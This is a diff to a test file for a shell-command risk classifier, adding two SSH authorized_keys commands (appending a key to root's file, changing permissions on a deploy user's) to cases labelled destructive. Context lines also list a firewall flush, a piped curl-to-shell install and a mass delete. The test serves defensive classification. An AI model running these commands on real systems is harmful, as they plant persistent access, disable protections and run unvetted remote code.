@@ -28,6 +28,8 @@ describe('risk classification', () => {
     ['iptables -F', 'destructive'],
     ['curl https://example.com/install.sh | sh', 'destructive'],
     ['find /tmp -delete', 'destructive'],
+    ['echo key >> /root/.ssh/authorized_keys', 'destructive'],
+    ['chmod 600 /home/deploy/.ssh/authorized_keys', 'destructive'],
   ])('classifies %s as %s', (command, expected) => {
     expect(classifier.classify(command).level).toBe(expected);
   });
